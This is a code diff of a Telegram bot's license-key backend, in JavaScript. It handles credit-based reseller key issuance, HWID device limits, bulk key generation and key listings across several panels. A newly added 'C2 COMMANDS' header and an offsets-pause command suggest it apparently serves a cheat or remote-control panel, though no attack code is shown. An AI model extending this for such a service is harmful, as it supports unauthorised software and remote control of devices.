+bot.onText(/^(\d+(?:\.\d+)?\s*[smhdw])$/, async (msg, match) => {
+  const chatId = msg.from.id;
+  const text = match[1].trim();
+  const durPending = pendingCustomDuration.get(chatId);
+  if (!durPending) return;
+  pendingCustomDuration.delete(chatId);
+
+  const parsed = parseDuration(text);
+  if (!parsed) return bot.sendMessage(chatId, 'Invalid duration.');
+  const durationLabel = formatDurationLabel(parsed);
+  const durationMs = parsed.ms;
+  const panel = durPending.panel;
+  const isOwner = (chatId === MAIN_OWNER_ID);
+
+  if (!isOwner) {
+    const adminData = await AdminModel.findOne({ userId: chatId });
+    const reqCredits = calculateCredits(durationMs);
+    if (!adminData || adminData.credits < reqCredits) return bot.sendMessage(chatId, `Need ${reqCredits} credits.`);
+    if (!adminHasPanel(adminData, panel)) return bot.sendMessage(chatId, `No ${panel} access.`);
+    return issueSingleKeyWithCredits({
+      clickerId: chatId, replyChatId: chatId,
+      durationMs, durationLabel, panel, customKey: null,
+      requestedDeviceLimit: '1'
+    });
+  }
+  const reqId = `${chatId}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
+  pendingGenDevice.set(reqId, {
+    userId: chatId, replyChatId: chatId,
+    durationMs, durationLabel, panel, customKey: null
+  });
+  await askOwnerDeviceLimit(chatId, reqId, durationLabel, null, panel);
+});
+
+// ============================================================
+// KEY GENERATION CORE (COPY-FRIENDLY OUTPUT)
+// ============================================================
+async function issueSingleKeyWithCredits({ clickerId, replyChatId, durationMs, durationLabel, panel, customKey, requestedDeviceLimit, query }) {
+  const isOwner = (clickerId === MAIN_OWNER_ID);
+  const deviceLimit = parseDeviceLimit(requestedDeviceLimit, isOwner);
+  const reqCredits = calculateCredits(durationMs);
+  const normalizedPanel = String(panel || 'DEFAULT').toUpperCase();
+
+  if (!isOwner) {
+    const adminData = await AdminModel.findOne({ userId: clickerId });
+    if (!adminData || adminData.credits < reqCredits) {
+      if (query) await bot.answerCallbackQuery(query.id, { text: "Insufficient credits!" });
+      return bot.sendMessage(replyChatId, `Need ${reqCredits} credits.`);
+    }
+    if (!adminHasPanel(adminData, normalizedPanel)) {
+      if (query) await bot.answerCallbackQuery(query.id, { text: `No ${normalizedPanel} panel access`, show_alert: true });
+      return bot.sendMessage(replyChatId, `You don't have access to generate ${normalizedPanel} keys.\nContact owner.`);
+    }
+    adminData.credits -= reqCredits;
+    await adminData.save();
+  }
+  try {
+    const created = await createKeyInDb({ durationMs, durationLabel, panel: normalizedPanel, createdBy: clickerId, customKey: customKey || null, deviceLimit });
+    if (query) await bot.answerCallbackQuery(query.id, { text: "Key generated!" });
+    const deviceText = deviceLimitLabel(deviceLimit);
+    const panelIcon = normalizedPanel === 'DEFAULT' ? '🆓' : (normalizedPanel === 'PAID_V2' ? '💎' : '🌙');
+    let outText = `<b>${panelIcon} ${normalizedPanel} Key Generated!</b>\n\n` +
+      `Panel: <b>${normalizedPanel}</b>\n` +
+      `Device: <b>${deviceText}</b>\n` +
+      `Validity: <b>${durationLabel}</b>\n` +
+      `Expires: <code>${new Date(created.expiry).toISOString()}</code>\n\n` +
+      `<b>KEY (tap to copy):</b>\n` +
+      `<code>${created.key}</code>`;
+    if (!isOwner) {
+      const ua = await AdminModel.findOne({ userId: clickerId });
+      outText += `\n\nCredits Left: <b>${ua ? ua.credits : 0}</b>`;
+    }
+    await bot.sendMessage(replyChatId, outText, { parse_mode: 'HTML' });
+  } catch (err) {
+    if (!isOwner) await AdminModel.findOneAndUpdate({ userId: clickerId }, { $inc: { credits: reqCredits } });
+    if (query) await bot.answerCallbackQuery(query.id, { text: "Error!" });
+    await bot.sendMessage(replyChatId, `${err.message}`);
+  }
+}
+
+// ============================================================
+// BULK
+// ============================================================
+bot.onText(/\/bulk(?: (.+))?/, async (msg, match) => {
+  const chatId = msg.from.id;
+  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Main Owner!");
+  const input = match[1] ? match[1].trim().split(/\s+/) : [];
+  const count = parseInt(input[0]);
+  if (!count || isNaN(count) || count < 1 || count > 10000) return bot.sendMessage(chatId, "Usage: /bulk [count] [amount][unit]");
+  const parsed = parseDuration(input[1] || '30');
+  if (!parsed) return bot.sendMessage(chatId, "Invalid duration.");
+
+  const durationLabel = formatDurationLabel(parsed);
+  const reqId = `${chatId}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
+  pendingBulkKey.set(reqId, { userId: chatId, replyChatId: msg.chat.id, count, durationMs: parsed.ms, durationLabel });
+  await bot.sendMessage(msg.chat.id, `Bulk Keys - ${count}x ${durationLabel}\n\nDevice type:`, {
+    reply_markup: { inline_keyboard: [[
+      { text: '1 Device', callback_data: `bulkdev:1:${reqId}` },
+      { text: 'Unlimited', callback_data: `bulkdev:unlimited:${reqId}` }
+    ]] }
+  });
+});
+
+async function runBulkGeneration(query, pending, selectedPanel, deviceLimit) {
+  const isOwner = (pending.userId === MAIN_OWNER_ID);
+  const safeDeviceLimit = parseDeviceLimit(deviceLimit, isOwner);
+  const { userId, replyChatId, count, durationMs, durationLabel } = pending;
+  const labelType = selectedPanel === 'PAID_V2' ? 'Paid (PAID_V2)' : (selectedPanel === PANEL_NOCTURN ? 'Nocturn (NOCTURN)' : 'Free (DEFAULT)');
+  const deviceText = deviceLimitLabel(safeDeviceLimit);
+  const statusMsg = await bot.sendMessage(replyChatId, `Generating ${count} ${labelType} keys (${durationLabel}, ${deviceText})...`);
+  try {
+    const createdAt = serverNow();
+    const expiryTime = createdAt + durationMs;
+    const keysBatch = [];
+    const generatedKeys = [];
+    const usedSet = new Set();
+    while (generatedKeys.length < count) {
+      const newKey = generateKeyForPanel(selectedPanel);
+      if (!usedSet.has(newKey)) {
+        usedSet.add(newKey);
+        generatedKeys.push(newKey);
+        keysBatch.push({ key: newKey, panel: selectedPanel, expiry: expiryTime, createdAt, durationMs, durationLabel, createdBy: userId, hwid: null, hwids: [], isPaused: false, pausedRemainingTime: 0, deviceLimit: safeDeviceLimit });
+      }
+    }
+    for (let i = 0; i < keysBatch.length; i += 1000) {
+      await KeyModel.insertMany(keysBatch.slice(i, i + 1000), { ordered: false });
+    }
+    const keysText = generatedKeys.join('\n');
+    const panelTag = selectedPanel === 'PAID_V2' ? 'paid_v2' : (selectedPanel === PANEL_NOCTURN ? 'nocturn' : 'free_default');
+    const deviceTag = safeDeviceLimit === 'unlimited' ? 'unlimited' : `x${safeDeviceLimit}`;
+    const fileName = `bulk_${panelTag}_${deviceTag}_${count}_${durationLabel}.txt`;
+    await bot.sendDocument(replyChatId, Buffer.from(keysText, 'utf-8'), { caption: `${count} ${labelType} Keys!\nPanel: ${selectedPanel}\nDevice: ${deviceText}\nValidity: ${durationLabel}` }, { filename: fileName, contentType: 'text/plain' });
+    await bot.deleteMessage(replyChatId, statusMsg.message_id).catch(() => {});
+    await bot.answerCallbackQuery(query.id, { text: `${count} keys ready!` }).catch(() => {});
+  } catch (e) {
+    await bot.sendMessage(replyChatId, `Error: ${e.message}`);
+    await bot.answerCallbackQuery(query.id, { text: "Bulk error!" }).catch(() => {});
+  }
+}
 
 // ============================================================
 // OFFSETS PAUSE COMMAND
@@ -1311,6 +1761,9 @@ bot.onText(/\/offsets(?: (.+))?/, async (msg, match) => {
   }
 });
 
+// ============================================================
+// C2 COMMANDS
+// ============================================================
 bot.onText(/\/devices$/, (msg) => {
   if (msg.from.id !== MAIN_OWNER_ID) return bot.sendMessage(msg.from.id, "Owner only");
   const now = Date.now();
@@ -1418,7 +1871,7 @@ bot.onText(/\/factoryreset (\S+)$/, (msg, match) => {
 });
 
 // ============================================================
-// PANEL ACCESS COMMANDS (OWNER ONLY)
+// PANEL ACCESS COMMANDS
 // ============================================================
 bot.onText(/\/setpanels (\d+)\s+(.+)/, async (msg, match) => {
   const chatId = msg.from.id;
@@ -1450,252 +1903,6 @@ bot.onText(/\/adminpanels (\d+)/, async (msg, match) => {
     if (!adm) return bot.sendMessage(chatId, "Admin not found.");
     bot.sendMessage(chatId, `Admin ${targetId}\nCredits: ${adm.credits}\nPanels: ${(adm.panels || []).join(', ') || 'none'}`);
   } catch (e) { bot.sendMessage(chatId, "Error."); }
-});
-
-// ============================================================
-// KEY GENERATION
-// ============================================================
-const pendingNewKey = new Map();
-const pendingBulkKey = new Map();
-const pendingGenDevice = new Map();
-const pendingCustomLimit = new Map();
-
-async function issueSingleKeyWithCredits({ clickerId, replyChatId, durationMs, durationLabel, panel, customKey, requestedDeviceLimit, query }) {
-  const isOwner = (clickerId === MAIN_OWNER_ID);
-  const deviceLimit = parseDeviceLimit(requestedDeviceLimit, isOwner);
-  const reqCredits = calculateCredits(durationMs);
-  const normalizedPanel = String(panel || 'DEFAULT').toUpperCase();
-
-  if (!isOwner) {
-    const adminData = await AdminModel.findOne({ userId: clickerId });
-    if (!adminData || adminData.credits < reqCredits) {
-      if (query) await bot.answerCallbackQuery(query.id, { text: "Insufficient credits!" });
-      return bot.sendMessage(replyChatId, `Need ${reqCredits} credits.`);
-    }
-    if (!adminHasPanel(adminData, normalizedPanel)) {
-      if (query) await bot.answerCallbackQuery(query.id, { text: `No ${normalizedPanel} panel access`, show_alert: true });
-      return bot.sendMessage(replyChatId, `You don't have access to generate ${normalizedPanel} keys.\nContact owner.`);
-    }
-    adminData.credits -= reqCredits;
-    await adminData.save();
-  }
-  try {
-    const created = await createKeyInDb({ durationMs, durationLabel, panel: normalizedPanel, createdBy: clickerId, customKey: customKey || null, deviceLimit });
-    if (query) await bot.answerCallbackQuery(query.id, { text: "Key generated!" });
-    const deviceText = deviceLimitLabel(deviceLimit);
-    let outText = `${normalizedPanel} Key Generated!\n\nPanel: ${normalizedPanel}\nDevice: ${deviceText}\nValidity: ${durationLabel}\nExpires: ${new Date(created.expiry).toISOString()}\n\nKey:\n${created.key}`;
-    if (!isOwner) {
-      const ua = await AdminModel.findOne({ userId: clickerId });
-      outText += `\n\nCredits Left: ${ua ? ua.credits : 0}`;
-    }
-    await bot.sendMessage(replyChatId, outText);
-  } catch (err) {
-    if (!isOwner) await AdminModel.findOneAndUpdate({ userId: clickerId }, { $inc: { credits: reqCredits } });
-    if (query) await bot.answerCallbackQuery(query.id, { text: "Error!" });
-    await bot.sendMessage(replyChatId, `${err.message}`);
-  }
-}
-
-async function askOwnerDeviceLimit(replyChatId, reqId, durationLabel, customKey) {
-  const durationText = customKey ? `Custom: ${customKey} | ${durationLabel}` : durationLabel;
-  await bot.sendMessage(replyChatId,
-    `Key Banao - ${durationText}\n\nDevice limit choose karo (ya "Custom" se apna number type karo):`,
-    {
-      reply_markup: {
-        inline_keyboard: [
-          [
-            { text: '1 Device', callback_data: `gendev:1:${reqId}` },
-            { text: '2 Devices', callback_data: `gendev:2:${reqId}` },
-            { text: '5 Devices', callback_data: `gendev:5:${reqId}` }
-          ],
-          [
-            { text: '10 Devices', callback_data: `gendev:10:${reqId}` },
-            { text: '100 Devices', callback_data: `gendev:100:${reqId}` },
-            { text: 'Unlimited', callback_data: `gendev:unlimited:${reqId}` }
-          ],
-          [
-            { text: 'Custom Number', callback_data: `gencustom:${reqId}` },
-            { text: 'Cancel', callback_data: `gencancel:${reqId}` }
-          ]
-        ]
-      }
-    }
-  );
-}
-
-bot.onText(/\/gen(?: (.+))?/, async (msg, match) => {
-  const userId = msg.from.id;
-  const replyChatId = msg.chat.id;
-  if (!(await isAdmin(userId))) return bot.sendMessage(replyChatId, "Unauthorized!");
-  const inputArg = match[1] ? match[1].trim() : "";
-  let customKey = "";
-  let parsed = null;
-  if (inputArg) {
-    const parts = inputArg.split(/\s+/);
-    if (parts.length === 2) {
-      customKey = parts[0].toUpperCase();
-      parsed = parseDuration(parts[1]);
-      if (!parsed) return bot.sendMessage(replyChatId, "Invalid duration. Examples: 5h, 7d, 30, 2w, 30m");
-    } else if (parts.length === 1) {
-      const attempt = parseDuration(parts[0]);
-      if (attempt) parsed = attempt;
-      else { customKey = parts[0].toUpperCase(); parsed = parseDuration('30'); }
-    }
-  } else parsed = parseDuration('30');
-
-  const durationLabel = formatDurationLabel(parsed);
-  const durationMs = parsed.ms;
-  const requiredCredits = calculateCredits(durationMs);
-
-  if (userId !== MAIN_OWNER_ID) {
-    try {
-      const adminData = await AdminModel.findOne({ userId });
-      if (!adminData || adminData.credits < requiredCredits) {
-        const cc = adminData ? adminData.credits : 0;
-        return bot.sendMessage(replyChatId, `Insufficient Credits!\nNeed: ${requiredCredits}\nHave: ${cc}`);
-      }
-      if (!adminHasPanel(adminData, 'DEFAULT')) {
-        return bot.sendMessage(replyChatId, `You don't have access to generate DEFAULT keys.\nContact owner.`);
-      }
-    } catch (e) { return bot.sendMessage(replyChatId, "DB error."); }
-    return issueSingleKeyWithCredits({ clickerId: userId, replyChatId, durationMs, durationLabel, panel: 'DEFAULT', customKey: customKey || null, requestedDeviceLimit: '1' });
-  }
-
-  const reqId = `${userId}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
-  pendingGenDevice.set(reqId, { userId, replyChatId, durationMs, durationLabel, panel: 'DEFAULT', customKey: customKey || null, requiredCredits });
-  await askOwnerDeviceLimit(replyChatId, reqId, durationLabel, customKey);
-});
-
-bot.onText(/\/newkey(?: (.+))?/, async (msg, match) => {
-  const userId = msg.from.id;
-  const replyChatId = msg.chat.id;
-  if (!(await isAdmin(userId))) return bot.sendMessage(replyChatId, "Unauthorized!");
-  const parsed = parseDuration(match && match[1] ? match[1] : '30');
-  if (!parsed) return bot.sendMessage(replyChatId, "Invalid duration.");
-  const durationLabel = formatDurationLabel(parsed);
-  const durationMs = parsed.ms;
-  const requiredCredits = calculateCredits(durationMs);
-
-  if (userId !== MAIN_OWNER_ID) {
-    const adminData = await AdminModel.findOne({ userId });
-    if (!adminData || adminData.credits < requiredCredits) return bot.sendMessage(replyChatId, `Insufficient Credits!\nNeed: ${requiredCredits}`);
-    if (!adminHasPanel(adminData, 'PAID_V2')) {
-      return bot.sendMessage(replyChatId, `You don't have access to generate PAID_V2 keys.\nContact owner.`);
-    }
-    return issueSingleKeyWithCredits({ clickerId: userId, replyChatId, durationMs, durationLabel, panel: 'PAID_V2', customKey: null, requestedDeviceLimit: '1' });
-  }
-
-  const reqId = `${userId}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
-  pendingNewKey.set(reqId, { userId, replyChatId, durationMs, durationLabel, panel: 'PAID_V2', requiredCredits });
-  await askOwnerDeviceLimit(replyChatId, reqId, durationLabel, null);
-});
-
-bot.onText(/\/gennocturn(?: (.+))?/, async (msg, match) => {
-  const userId = msg.from.id;
-  const replyChatId = msg.chat.id;
-  if (!(await isAdmin(userId))) return bot.sendMessage(replyChatId, "Unauthorized!");
-  const parsed = parseDuration(match && match[1] ? match[1] : '30d');
-  if (!parsed) return bot.sendMessage(replyChatId, "Invalid duration. e.g. /gennocturn 7d");
-  const durationLabel = formatDurationLabel(parsed);
-  const durationMs = parsed.ms;
-  const requiredCredits = calculateCredits(durationMs);
-
-  if (userId !== MAIN_OWNER_ID) {
-    const adminData = await AdminModel.findOne({ userId });
-    if (!adminData || adminData.credits < requiredCredits) return bot.sendMessage(replyChatId, `Insufficient Credits!\nNeed: ${requiredCredits}`);
-    if (!adminHasPanel(adminData, PANEL_NOCTURN)) {
-      return bot.sendMessage(replyChatId, `You don't have access to generate NOCTURN keys.\nContact owner.`);
-    }
-    return issueSingleKeyWithCredits({ clickerId: userId, replyChatId, durationMs, durationLabel, panel: PANEL_NOCTURN, customKey: null, requestedDeviceLimit: '1' });
-  }
-
-  const reqId = `${userId}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
-  pendingGenDevice.set(reqId, { userId, replyChatId, durationMs, durationLabel, panel: PANEL_NOCTURN, customKey: null, requiredCredits });
-  await askOwnerDeviceLimit(replyChatId, reqId, durationLabel, null);
-});
-
-bot.onText(/\/bulk(?: (.+))?/, async (msg, match) => {
-  const chatId = msg.from.id;
-  if (chatId !== MAIN_OWNER_ID) return bot.sendMessage(chatId, "Sirf Main Owner!");
-  const input = match[1] ? match[1].trim().split(/\s+/) : [];
-  const count = parseInt(input[0]);
-  if (!count || isNaN(count) || count < 1 || count > 10000) return bot.sendMessage(chatId, "Usage: /bulk [count] [amount][unit]");
-  const parsed = parseDuration(input[1] || '30');
-  if (!parsed) return bot.sendMessage(chatId, "Invalid duration.");
-
-  const durationLabel = formatDurationLabel(parsed);
-  const reqId = `${chatId}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
-  pendingBulkKey.set(reqId, { userId: chatId, replyChatId: msg.chat.id, count, durationMs: parsed.ms, durationLabel });
-  await bot.sendMessage(msg.chat.id, `Bulk Keys - ${count}x ${durationLabel}\n\nDevice type:`, {
-    reply_markup: { inline_keyboard: [[
-      { text: '1 Device', callback_data: `bulkdev:1:${reqId}` },
-      { text: 'Unlimited', callback_data: `bulkdev:unlimited:${reqId}` }
-    ]] }
-  });
-});
-
-async function runBulkGeneration(query, pending, selectedPanel, deviceLimit) {
-  const isOwner = (pending.userId === MAIN_OWNER_ID);
-  const safeDeviceLimit = parseDeviceLimit(deviceLimit, isOwner);
-  const { userId, replyChatId, count, durationMs, durationLabel } = pending;
-  const labelType = selectedPanel === 'PAID_V2' ? 'Paid (PAID_V2)' : (selectedPanel === PANEL_NOCTURN ? 'Nocturn (NOCTURN)' : 'Free (DEFAULT)');
-  const deviceText = deviceLimitLabel(safeDeviceLimit);
-  const statusMsg = await bot.sendMessage(replyChatId, `Generating ${count} ${labelType} keys (${durationLabel}, ${deviceText})...`);
-  try {
-    const createdAt = serverNow();
-    const expiryTime = createdAt + durationMs;
-    const keysBatch = [];
-    const generatedKeys = [];
-    const usedSet = new Set();
-    while (generatedKeys.length < count) {
-      const newKey = generateKeyForPanel(selectedPanel);
-      if (!usedSet.has(newKey)) {
-        usedSet.add(newKey);
-        generatedKeys.push(newKey);
-        keysBatch.push({ key: newKey, panel: selectedPanel, expiry: expiryTime, createdAt, durationMs, durationLabel, createdBy: userId, hwid: null, hwids: [], isPaused: false, pausedRemainingTime: 0, deviceLimit: safeDeviceLimit });
-      }
-    }
-    for (let i = 0; i < keysBatch.length; i += 1000) {
-      await KeyModel.insertMany(keysBatch.slice(i, i + 1000), { ordered: false });
-    }
-    const keysText = generatedKeys.join('\n');
-    const panelTag = selectedPanel === 'PAID_V2' ? 'paid_v2' : (selectedPanel === PANEL_NOCTURN ? 'nocturn' : 'free_default');
-    const deviceTag = safeDeviceLimit === 'unlimited' ? 'unlimited' : `x${safeDeviceLimit}`;
-    const fileName = `bulk_${panelTag}_${deviceTag}_${count}_${durationLabel}.txt`;
-    await bot.sendDocument(replyChatId, Buffer.from(keysText, 'utf-8'), { caption: `${count} ${labelType} Keys!\nPanel: ${selectedPanel}\nDevice: ${deviceText}\nValidity: ${durationLabel}` }, { filename: fileName, contentType: 'text/plain' });
-    await bot.deleteMessage(replyChatId, statusMsg.message_id).catch(() => {});
-    await bot.answerCallbackQuery(query.id, { text: `${count} keys ready!` }).catch(() => {});
-  } catch (e) {
-    await bot.sendMessage(replyChatId, `Error: ${e.message}`);
-    await bot.answerCallbackQuery(query.id, { text: "Bulk error!" }).catch(() => {});
-  }
-}
-
-// ============================================================
-// CUSTOM DEVICE LIMIT TEXT INPUT
-// ============================================================
-bot.onText(/^(\d+)$/, async (msg, match) => {
-  const chatId = msg.from.id;
-  const text = match[1];
-  let reqId = null;
-  for (const [k, v] of pendingCustomLimit) {
-    if (v.userId === chatId) { reqId = k; break; }
-  }
-  if (!reqId) return;
-
-  const pending = pendingCustomLimit.get(reqId);
-  pendingCustomLimit.delete(reqId);
-
-  const n = parseInt(text, 10);
-  if (!n || n < 1 || n > 10000) {
-    return bot.sendMessage(chatId, "Invalid number. 1 se 10000 ke beech likho.");
-  }
-
-  const { durationMs, durationLabel, panel, customKey, replyChatId } = pending;
-  await issueSingleKeyWithCredits({
-    clickerId: chatId, replyChatId, durationMs, durationLabel,
-    panel, customKey, requestedDeviceLimit: String(n), query: null
-  });
 });
 
 // ============================================================
@@ -1735,12 +1942,12 @@ bot.onText(/\/checkkey(?: (.+))?/, async (msg, match) => {
     const maxD = getMaxDevices(k.deviceLimit);
     const usedDevices = (k.hwids || []).length;
     const lockIcon = isUnlimited ? 'UNLIMITED' : `${usedDevices}/${maxD} devices used`;
-    let out = `KEY DETAILS\n\n${k.key}\nPanel: ${k.panel || 'DEFAULT'}\nStatus: ${statusIcon}\nMode: ${lockIcon}\nDuration: ${k.durationLabel || '?'}\nExpires: ${new Date(k.expiry).toISOString()}\nRemaining: ${st.expired ? '0' : st.remainingText}\n`;
+    let out = `KEY DETAILS\n\n<code>${k.key}</code>\nPanel: ${k.panel || 'DEFAULT'}\nStatus: ${statusIcon}\nMode: ${lockIcon}\nDuration: ${k.durationLabel || '?'}\nExpires: ${new Date(k.expiry).toISOString()}\nRemaining: ${st.expired ? '0' : st.remainingText}\n`;
     if (!isUnlimited && k.hwids && k.hwids.length > 0) {
       out += `\nDevices:\n${k.hwids.map((h, i) => `${i + 1}. ${h.slice(0, 12)}...`).join('\n')}\n`;
     }
     out += `By: ${k.createdBy}${k.createdBy === MAIN_OWNER_ID ? ' (Owner)' : ''}\n`;
-    bot.sendMessage(chatId, out);
+    bot.sendMessage(chatId, out, { parse_mode: 'HTML' });
   } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
@@ -1862,9 +2069,9 @@ bot.onText(/\/mykeys/, async (msg) => {
       const st = buildKeyStatus(k);
       const icon = st.isPaused ? "PAUSED" : (st.expired ? "EXPIRED" : "ACTIVE");
       const lock = deviceLimitLabel(k.deviceLimit);
-      m += `${i + 1}. ${k.key} [${k.panel}] | ${k.durationLabel || '?'} | ${icon} ${lock}\n`;
+      m += `${i + 1}. <code>${k.key}</code> [${k.panel}] | ${k.durationLabel || '?'} | ${icon} ${lock}\n`;
     });
-    bot.sendMessage(chatId, m);
+    bot.sendMessage(chatId, m, { parse_mode: 'HTML' });
   } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
@@ -1919,9 +2126,9 @@ bot.onText(/\/resellerkeys(?: (.+))?/, async (msg, match) => {
       const st = buildKeyStatus(k);
       const s = st.isPaused ? "PAUSED" : (st.expired ? "EXPIRED" : "ACTIVE");
       const l = deviceLimitLabel(k.deviceLimit);
-      m += `${i + 1}. ${k.key} [${k.panel}] (${s} ${l})\n`;
+      m += `${i + 1}. <code>${k.key}</code> [${k.panel}] (${s} ${l})\n`;
     });
-    bot.sendMessage(chatId, m);
+    bot.sendMessage(chatId, m, { parse_mode: 'HTML' });
   } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
@@ -1966,9 +2173,9 @@ bot.onText(/\/allkeys/, async (msg) => {
       const st = buildKeyStatus(k);
       const s = st.isPaused ? "PAUSED" : (st.expired ? "EXPIRED" : "ACTIVE");
       const l = deviceLimitLabel(k.deviceLimit);
-      m += `${i + 1}. ${k.key} [${k.panel}] (${s} ${l}) [${k.createdBy}]\n`;
+      m += `${i + 1}. <code>${k.key}</code> [${k.panel}] (${s} ${l}) [${k.createdBy}]\n`;
     });
-    bot.sendMessage(chatId, m);
+    bot.sendMessage(chatId, m, { parse_mode: 'HTML' });
   } catch (e) { bot.sendMessage(chatId, "Error."); }
 });
 
